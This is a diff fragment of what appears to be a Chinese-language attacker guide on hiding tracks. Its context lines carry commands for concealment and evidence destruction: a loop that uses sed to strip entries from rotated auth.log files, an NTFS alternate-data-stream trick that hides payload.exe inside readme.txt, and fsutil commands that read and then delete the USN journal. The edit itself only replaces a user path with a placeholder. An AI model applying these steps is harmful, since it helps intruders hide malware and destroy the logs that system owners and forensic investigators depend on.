@@ -161,8 +161,8 @@ for f in /var/log/auth.log.*; do case "$f" in *.gz) gunzip -k "$f"; sed -i '/<YO
 **NTFS 侧还有两个藏身/骗证点**：
 
 ```cmd
-type payload.exe > C:\Users\Public\Documents\readme.txt:payload.exe     :: ADS 藏载荷
-dir /r C:\Users\Public\Documents\readme.txt
+type payload.exe > C:\Users\<USER>\Documents\readme.txt:payload.exe     :: ADS 藏载荷
+dir /r C:\Users\<USER>\Documents\readme.txt
 fsutil usn readjournal C: csv > usn.csv & findstr /i "<NAME>" usn.csv   :: 先看它记了什么
 fsutil usn deletejournal /d C:                                          :: 再删（/n 是不再新建）
 ```
